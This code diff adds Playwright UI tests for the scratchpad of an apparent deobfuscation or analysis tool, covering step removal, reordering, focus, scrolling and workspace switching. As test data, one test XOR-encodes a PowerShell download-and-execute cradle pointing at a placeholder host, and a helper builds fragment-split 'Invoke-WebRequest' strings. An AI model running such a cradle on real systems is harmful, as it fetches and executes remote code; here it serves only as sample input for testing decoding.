@@ -101,8 +101,239 @@ async function addStep(page: Page, query: string): Promise<void> {
   await settle(page);
 }
 
+// A scratchpad with a 30-line input and `n` Reverse steps after it, each
+// card marked (`__k`, its position now) so that a test can tell whether
+// it is still the same element later.
+async function recipeOf(page: Page, n: number): Promise<void> {
+  await openScratchpad(page);
+  await page.evaluate((n) => {
+    const app = (window as any).app;
+    const s = app._scratchCurrent;
+    const lines = Array.from({ length: 30 }, (_, i) => `$v${i} = 'Inv' + 'oke' + '-Web' + 'Req' + 'uest' # line ${i}`);
+    app._scratchSetInput(s, { text: lines.join('\n') });
+    for (let i = 0; i < n; i++) app._scratchAddStep(s, 'reverse', {}, { index: s.recipe.steps.length });
+  }, n);
+  await settle(page);
+  await page.evaluate(() => {
+    document.querySelectorAll('#scratch-root .sp-step').forEach((el, k) => { (el as any).__k = k; });
+  });
+}
+
+// The marks of the step cards, in their order on screen (-1: a card
+// built since the marks were set).
+async function cardMarks(page: Page): Promise<number[]> {
+  return page.evaluate(() => Array.from(document.querySelectorAll('#scratch-root .sp-step'))
+    .map(el => ((el as any).__k == null ? -1 : (el as any).__k)));
+}
+
+// Where focus is: the mark of the step card it is in (-1 for the input
+// card, null outside any card), whether it is inside the scratchpad, and
+// the element's tag.
+async function focusAt(page: Page): Promise<{ card: number | null; inside: boolean; tag: string }> {
+  return page.evaluate(() => {
+    const a = document.activeElement as HTMLElement | null;
+    const card = a && a.closest('.sp-card');
+    return {
+      card: !card ? null : card.classList.contains('sp-input-card') ? -1 : ((card as any).__k ?? -2),
+      inside: !!(a && a.closest('#scratch-root .scratchpad')),
+      tag: a ? a.tagName : '',
+    };
+  });
+}
+
+const mainScroll = (page: Page) => page.evaluate(() => document.querySelector('#scratch-root .sp-main')!.scrollTop);
+
+// The first step card whose top is at least `from` px below the top of
+// the column, and that is wholly inside it (so that a click on it does
+// not scroll the column).
+async function visibleCard(page: Page, from: number): Promise<number> {
+  return page.evaluate((from) => {
+    const m = document.querySelector('#scratch-root .sp-main')!.getBoundingClientRect();
+    const cards = Array.from(document.querySelectorAll('#scratch-root .sp-step'));
+    return cards.findIndex(c => {
+      const r = c.getBoundingClientRect();
+      return r.top >= m.top + from && r.bottom <= m.bottom;
+    });
+  }, from);
+}
+
 test.describe('scratchpad', () => {
   test.beforeEach(async ({ page }) => { await gotoBundle(page); });
+
+  test('a step removed by its button: the column, the other cards and focus stay; Alt+N still works', async ({ page }) => {
+    await recipeOf(page, 9);
+    // A height set by hand (the resize grip writes it inline) on step 2.
+    await page.evaluate(() => {
+      (document.querySelectorAll('#scratch-root .sp-step')[1].querySelector('.sp-out textarea') as HTMLElement).style.height = '400px';
+      document.querySelector('#scratch-root .sp-main')!.scrollTop = 600;
+    });
+    expect(await mainScroll(page)).toBe(600);
+    const k = await visibleCard(page, 150);
+    expect(k).toBeGreaterThan(1);
+    const topsAbove = () => page.evaluate((k) => Array.from(document.querySelectorAll('#scratch-root .sp-step')).slice(0, k)
+      .map(c => Math.round(c.getBoundingClientRect().top)), k);
+    const above = await topsAbove();
+    await page.locator('#scratch-root .sp-step').nth(k).locator('.sp-remove').click();
+    await settle(page);
+    expect(await mainScroll(page)).toBe(600);
+    expect(await topsAbove()).toEqual(above);
+    expect(await cardMarks(page)).toEqual([0, 1, 2, 3, 4, 5, 6, 7, 8].filter(m => m !== k));
+    expect(await page.evaluate(() => (document.querySelectorAll('#scratch-root .sp-step')[1].querySelector('.sp-out textarea') as HTMLElement).style.height)).toBe('400px');
+    // Focus is on the card that took the removed one's place.
+    expect(await focusAt(page)).toEqual({ card: k + 1, inside: true, tag: 'SECTION' });
+    // The scratchpad's keys work straight away.
+    await page.keyboard.press('Alt+KeyN');
+    await expect(page.locator('#scratch-root .sp-picker')).toBeVisible();
+    expect(await mainScroll(page)).toBe(600);
+  });
+
+  test('the last step removed: focus goes to the one before it, then to the input', async ({ page }) => {
+    await recipeOf(page, 2);
+    await page.locator('#scratch-root .sp-step').nth(1).locator('.sp-remove').click();
+    await settle(page);
+    expect(await focusAt(page)).toEqual({ card: 0, inside: true, tag: 'SECTION' });
+    await page.locator('#scratch-root .sp-step').nth(0).locator('.sp-remove').click();
+    await settle(page);
+    expect(await focusAt(page)).toEqual({ card: -1, inside: true, tag: 'SECTION' });
+  });
+
+  test('a step moved: the other cards stay, with their hand-set heights; focus stays with the moved card', async ({ page }) => {
+    await recipeOf(page, 4);
+    await page.evaluate(() => {
+      (document.querySelectorAll('#scratch-root .sp-step')[0].querySelector('.sp-out textarea') as HTMLElement).style.height = '333px';
+    });
+    // Watch which cards leave the column, if only for a moment.
+    await page.evaluate(() => {
+      const w = window as any;
+      w.__moved = [];
+      new MutationObserver((recs) => {
+        for (const r of recs) r.removedNodes.forEach(n => w.__moved.push((n as any).__k));
+      }).observe(document.querySelector('#scratch-root .sp-steps')!, { childList: true });
+    });
+    await page.locator('#scratch-root .sp-step').nth(2).locator('button[aria-label="Move step up"]').click();
+    await settle(page);
+    expect(await cardMarks(page)).toEqual([0, 2, 1, 3]);
+    expect(await page.evaluate(() => (document.querySelectorAll('#scratch-root .sp-step')[0].querySelector('.sp-out textarea') as HTMLElement).style.height)).toBe('333px');
+    // The card that has focus is not the one taken out and put back.
+    expect(await page.evaluate(() => (window as any).__moved)).toEqual([1]);
+    expect(await focusAt(page)).toEqual({ card: 2, inside: true, tag: 'BUTTON' });
+    // From the keyboard, on the card: it moves, and keeps focus.
+    await page.locator('#scratch-root .sp-step').nth(1).focus();
+    await page.keyboard.press('Alt+Shift+ArrowDown');
+    await settle(page);
+    expect(await cardMarks(page)).toEqual([0, 1, 2, 3]);
+    expect(await focusAt(page)).toEqual({ card: 2, inside: true, tag: 'SECTION' });
+    expect(await page.evaluate(() => (window as any).__moved)).toEqual([1, 1]);
+    // Numbers and their labels follow the order.
+    expect(await page.locator('#scratch-root .sp-step .sp-num').allTextContents()).toEqual(['1', '2', '3', '4']);
+    expect(await page.locator('#scratch-root .sp-step').nth(2).locator('.sp-toggle input').getAttribute('aria-label')).toBe('Step 3 on');
+    expect(await page.locator('#scratch-root .sp-step').nth(2).locator('.sp-out textarea').getAttribute('aria-label')).toBe('Output of step 3');
+  });
+
+  test('an XOR candidate taken: that card is rebuilt, the others stay with their hand-set heights', async ({ page }) => {
+    await openScratchpad(page);
+    const secret = "IEX (New-Object Net.WebClient).DownloadString('http://paste.example.invalid/a.ps1')";
+    const hex = Buffer.from(secret).map(b => b ^ 0x4a).toString('hex');
+    await page.locator('#scratch-root .sp-input-card textarea').fill(hex);
+    await settle(page);
+    await addStep(page, 'from hex');
+    await addStep(page, 'xor brute');
+    await addStep(page, 'reverse');
+    await page.evaluate(() => {
+      document.querySelectorAll('#scratch-root .sp-step').forEach((el, k) => { (el as any).__k = k; });
+      (document.querySelector('#scratch-root .sp-input-card .sp-out textarea') as HTMLElement).style.height = '210px';
+      (document.querySelectorAll('#scratch-root .sp-step')[2].querySelector('.sp-out textarea') as HTMLElement).style.height = '250px';
+    });
+    await page.locator('#scratch-root .sp-step').nth(1).locator('.sp-cand', { hasText: '0x4a' }).click();
+    await settle(page);
+    expect(await cardMarks(page)).toEqual([0, -1, 2]);
+    expect(await page.locator('#scratch-root .sp-step').nth(1).getAttribute('data-op')).toBe('xor');
+    expect(await stepText(page, 2)).toBe(secret);
+    expect(await page.evaluate(() => (document.querySelector('#scratch-root .sp-input-card .sp-out textarea') as HTMLElement).style.height)).toBe('210px');
+    expect(await page.evaluate(() => (document.querySelectorAll('#scratch-root .sp-step')[2].querySelector('.sp-out textarea') as HTMLElement).style.height)).toBe('250px');
+    expect((await focusAt(page)).inside).toBe(true);
+  });
+
+  test('Esc in the picker gives focus back; Alt+N opens it again', async ({ page }) => {
+    await recipeOf(page, 2);
+    await page.locator('#scratch-root .sp-step').nth(0).focus();
+    await page.keyboard.press('Alt+KeyN');
+    await expect(page.locator('#scratch-root .sp-picker-search')).toBeFocused();
+    await page.keyboard.press('Escape');
+    await expect(page.locator('#scratch-root .sp-picker')).toHaveCount(0);
+    expect(await focusAt(page)).toEqual({ card: 0, inside: true, tag: 'SECTION' });
+    await page.keyboard.press('Alt+KeyN');
+    await expect(page.locator('#scratch-root .sp-picker')).toBeVisible();
+  });
+
+  test('a step added at the end is scrolled into view, whole when it fits', async ({ page }) => {
+    await recipeOf(page, 4);
+    await page.locator('#scratch-root .sp-step').nth(3).locator('.sp-card-head').click({ position: { x: 300, y: 10 } });
+    await page.evaluate(() => { document.querySelector('#scratch-root .sp-main')!.scrollTop = 0; });
+    await addStep(page, 'reverse');
+    const at = await page.evaluate(() => {
+      const m = document.querySelector('#scratch-root .sp-main')!.getBoundingClientRect();
+      const cards = document.querySelectorAll('#scratch-root .sp-step');
+      const c = cards[cards.length - 1].getBoundingClientRect();
+      return { n: cards.length, top: c.top, bottom: c.bottom, height: c.height, mTop: m.top, mBottom: m.bottom };
+    });
+    expect(at.n).toBe(5);
+    expect(at.height).toBeLessThan(at.mBottom - at.mTop);
+    expect(at.top).toBeGreaterThanOrEqual(at.mTop);
+    expect(at.bottom).toBeLessThanOrEqual(at.mBottom);
+    expect(await stepText(page, 5)).not.toBe('');
+  });
+
+  test('Open in analyser and back keeps the column\'s scroll and focus', async ({ page }) => {
+    await recipeOf(page, 9);
+    await page.evaluate(() => { document.querySelector('#scratch-root .sp-main')!.scrollTop = 600; });
+    const k = await visibleCard(page, 100);
+    expect(k).toBeGreaterThan(0);
+    // From the keyboard: focus on the step's Open button, then Enter.
+    await page.evaluate((k) => {
+      const card = document.querySelectorAll('#scratch-root .sp-step')[k];
+      const open = card.querySelector('.sp-out-bar .sp-open') as HTMLElement;
+      (open as any).__open = true;
+      open.focus({ preventScroll: true });
+    }, k);
+    expect(await mainScroll(page)).toBe(600);
+    await page.keyboard.press('Enter');
+    await settle(page);
+    expect(await page.evaluate(() => document.body.classList.contains('has-scratchpad'))).toBe(false);
+    await page.locator('#breadcrumbs .crumb').first().click();
+    await settle(page);
+    expect(await page.evaluate(() => document.body.classList.contains('has-scratchpad'))).toBe(true);
+    expect(await mainScroll(page)).toBe(600);
+    expect(await page.evaluate(() => !!(document.activeElement as any).__open)).toBe(true);
+    expect(await focusAt(page)).toEqual({ card: k, inside: true, tag: 'BUTTON' });
+  });
+
+  test('a workspace switch and back keeps the column\'s scroll, focus and the selection', async ({ page }) => {
+    await recipeOf(page, 9);
+    await page.evaluate(() => { document.querySelector('#scratch-root .sp-main')!.scrollTop = 600; });
+    const k = await visibleCard(page, 100);
+    expect(k).toBeGreaterThan(0);
+    await page.locator('#scratch-root .sp-step').nth(k).locator('.sp-out textarea').evaluate((el: HTMLTextAreaElement) => {
+      el.focus({ preventScroll: true });
+      el.setSelectionRange(3, 10);
+    });
+    const scroll = await mainScroll(page);
+    // A second scratchpad from the Open menu, then the first again from the
+    // workspace menu.
+    await openScratchpad(page);
+    await settle(page);
+    expect(await page.locator('#scratch-root .sp-step').count()).toBe(0);
+    await page.click('#btn-ws');
+    await page.locator('.ws-tile', { has: page.locator('.ws-tile-name', { hasText: /^Scratchpad$/ }) }).locator('.ws-tile-open').click();
+    await settle(page);
+    expect(await page.locator('#scratch-root .sp-step').count()).toBe(9);
+    expect(await mainScroll(page)).toBe(scroll);
+    expect(await focusAt(page)).toEqual({ card: k, inside: true, tag: 'TEXTAREA' });
+    expect(await page.evaluate(() => {
+      const ta = document.activeElement as HTMLTextAreaElement;
+      return [ta.selectionStart, ta.selectionEnd];
+    })).toEqual([3, 10]);
+  });
 
   test('paste, add steps, see each output and the indicators beside it', async ({ page }) => {
     await openScratchpad(page);
